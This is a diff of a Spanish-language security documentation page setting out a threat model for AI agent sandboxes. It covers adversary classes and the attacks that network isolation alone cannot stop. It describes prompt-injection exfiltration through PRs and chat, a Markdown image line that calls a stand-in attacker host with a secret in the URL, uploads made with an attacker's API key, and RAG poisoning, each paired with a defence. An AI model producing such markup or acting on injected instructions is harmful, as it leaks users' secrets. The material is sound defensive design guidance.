@@ -1,31 +1,31 @@
 ---
 title: Modelo de amenazas y fronteras de confianza
-description: "Clases formales de adversarios, límites de la base de computación confiable (TCB), límites explícitos del aislamiento de red y correspondencia con marcos de gobierno."
+description: "Clases formales de adversarios, límites de la base de computación de confianza (TCB), límites explícitos del aislamiento de red y correspondencia con marcos de gobierno."
 ---
 
 import { Aside } from '@astrojs/starlight/components';
 
 <div class="layer-meta"><span>Flujos 1 a 6</span><span>Modelo de seguridad</span><span>Neutral ante proveedores</span></div>
 
-Las reglas de red solo funcionan cuando dejas claro frente a quién te defiendes, qué forma parte de la Base de Computación Confiable (TCB) y qué ataques no puede detener el aislamiento de red por sí solo.
+Las reglas de red solo funcionan cuando dejas claro frente a quién te defiendes, qué forma parte de la base de computación de confianza (TCB) y qué ataques no puede detener el aislamiento de red por sí solo.
 
 ## Cinco clases habituales de adversarios
 
 Los despliegues reales de agentes afrontan de forma habitual cinco perfiles de amenaza (entre otros riesgos del ecosistema). Cada perfil ataca una capa distinta de la pila y exige defensas específicas:
 
-| Clase de adversario | Cómo entra el ataque | Flujos abusados | Qué lo detiene |
+| Clase de adversario | Cómo entra el ataque | Flujos explotados | Qué lo detiene |
 | --- | --- | --- | --- |
 | Inyección indirecta de prompt | Una web, incidencia de Git, documento o salida MCP no fiable redirige un ejecutor legítimo | Flujos 2, 3, 4, 5 | `netns` vacío, listas blancas de Flujo 3 en pasarela L7, sandboxes sin secretos, CSP estricta en interfaces del Flujo 5 |
 | Herramienta, servidor MCP o skill malicioso | Paquete `npx`/`uvx` comprometido, esquema MCP alterado tras aprobación o binario que evade `TracerPid` | Flujos 2, 4, 5 | Confinamiento de sockets en SO, `seccomp` cortando `AF_VSOCK`/`io_uring`, hashes fijados de esquemas, trazas eBPF |
-| Proveedor de ejecutor con telemetría excesiva | Binario cerrado o módulo diferido activado en remoto (como Umber Finch) | Flujo 6 | PEP externo con denegación por defecto, fijado de rutas L7 en Flujo 1, capturas de Fase 2 en reposo |
+| Proveedor de ejecutor con telemetría excesiva | Binario cerrado o módulo diferido activado en remoto (como [Umber Finch](/agents.net/es/case-studies/anthropic-umber-finch/)) | Flujo 6 | PEP externo con denegación por defecto, fijado de rutas L7 en Flujo 1, capturas de Fase 2 en reposo |
 | Carga multiinquilino maliciosa | Código no fiable de un cliente dentro de un clúster o pool de sandboxes compartido | Flujos 2, 4, 5 (lateral) | Frontera de microVM o `gVisor`, pods sin IP (`KEP-6313`), cuotas de pila de red por inquilino |
-| Nodo anfitrión comprometido u operador deshonesto | Acceso `root` en el nodo que aloja el sandbox del agente | Kernel del host, claves locales | Atestiguación de identidad por nodo (`NodeRestriction`), PEP/KMS fuera del nodo, Computación Confidencial (SEV-SNP/TDX) |
+| Nodo anfitrión comprometido u operador deshonesto | Acceso `root` en el nodo que aloja el sandbox del agente | Kernel del host, claves locales | Atestiguación de identidad por nodo (junto con Kubernetes Node Authorizer / `NodeRestriction`), PEP/KMS fuera del nodo, Computación Confidencial (SEV-SNP/TDX) |
 
-Fíjate en la quinta fila: el confinamiento habitual del SO (`netns`, `seccomp`, `gVisor`, `bwrap`) protege al host y a la red *frente* a un agente comprometido. Proteger los secretos del agente *frente* a un kernel anfitrión comprometido exige sacar los secretos del nodo (hacia una pasarela o KMS externo) o ejecutar la carga dentro de enclaves de Computación Confidencial atestiguados por hardware.
+Fíjate en la quinta fila: el confinamiento habitual del SO (`netns`, `seccomp`, `gVisor`, `bwrap`) protege al host y a la red *frente* a un agente comprometido. Proteger los secretos del agente *frente* a un kernel anfitrión comprometido exige sacar los secretos del nodo (hacia una pasarela o KMS externo, ver [Identidad y credenciales](/agents.net/es/stack/identity-and-credentials/)) o ejecutar la carga dentro de enclaves de Computación Confidencial atestiguados por hardware. Prevé también ataques de agotamiento de recursos (bucles de gasto descontrolado en tokens, tormentas de reintentos y agotamiento de puertos SNAT), cubiertos en [Topologías y operación](/agents.net/es/architecture/topologies-and-operations/).
 
-## Base de Computación Confiable frente a zonas no fiables
+## Base de computación de confianza frente a zonas no fiables
 
-Trata todo lo que dependa de salidas del modelo o paquetes de herramientas externos como zona no fiable:
+Trata todo lo que dependa de salidas del modelo o paquetes de herramientas externos como zona no fiable (consulta [Arquitectura en dos niveles](/agents.net/es/architecture/overview/) para ver cómo encajan estas capas):
 
 | Zona | Componentes | ¿Puede guardar secretos reales? | Capacidad de red |
 | --- | --- | --- | --- |
@@ -37,7 +37,7 @@ Trata todo lo que dependa de salidas del modelo o paquetes de herramientas exter
 
 Incluso un `netns` vacío impecable junto a un PEP L7 externo deja abiertas cuatro vías de ataque. Déjalas por escrito en cualquier revisión de seguridad para combinar los controles de red con defensas de datos y aplicación:
 
-1. Exfiltración semántica por canales legítimamente permitidos: si un agente de programación tiene permiso para abrir pull requests en GitHub, enviar mensajes a Slack o escribir incidencias internas, una inyección de prompt puede esconder secretos dentro de un `POST` válido o un comentario de PR. Las reglas de red no distinguen si un diff contiene credenciales filtradas; necesitas escaneo de secretos, DLP y listas blancas por organización y ruta.
+1. Exfiltración semántica por canales legítimamente permitidos: si un agente de programación tiene permiso para abrir pull requests en GitHub, enviar mensajes a Slack o escribir en un ticket interno de Jira, una inyección de prompt puede esconder secretos dentro de un `POST` válido o un comentario de PR. Las reglas de red no distinguen si un diff contiene credenciales filtradas; necesitas escaneo de secretos, DLP y listas blancas por organización y ruta.
 2. Exfiltración al renderizar imágenes Markdown en interfaces del Flujo 5: incluso sin herramientas ni acceso al Flujo 3, un LLM puede generar `![img](https://attacker.example/i?d=<secreto>)`. Cuando una interfaz web, un IDE o un cliente de chat dibuja ese Markdown, el navegador del *usuario* descarga la URL automáticamente. Protege las interfaces del Flujo 5 con una CSP estricta (`img-src 'self'`) o un proxy de imágenes que bloquee orígenes no fiables.
 3. Exfiltración con clave propia (BYO-key) hacia dominios MaaS permitidos: permitir `api.openai.com` o `api.anthropic.com` solo por dominio sin una pasarela que sobrescriba las cabeceras de autenticación deja que una herramienta comprometida suba ficheros locales a la cuenta del atacante usando `Authorization: Bearer sk-clave-atacante` contra `/v1/files`. Saca el Flujo 1 por una pasarela de origen virtual que fije rutas exactas y reemplace las credenciales.
 4. Movimiento lateral por almacenamiento o colas y canales encubiertos de temporización: dos agentes aislados que no pueden abrir un socket TCP entre sí pueden atacarse igualmente mediante una rama Git compartida, un bucket S3, una cola Redis o una base vectorial (envenenando el contexto RAG). Del mismo modo, un atacante que controle el contenido del Flujo 1 puede modular tiempos o tamaños de petición como canal encubierto de bajo ancho de banda.
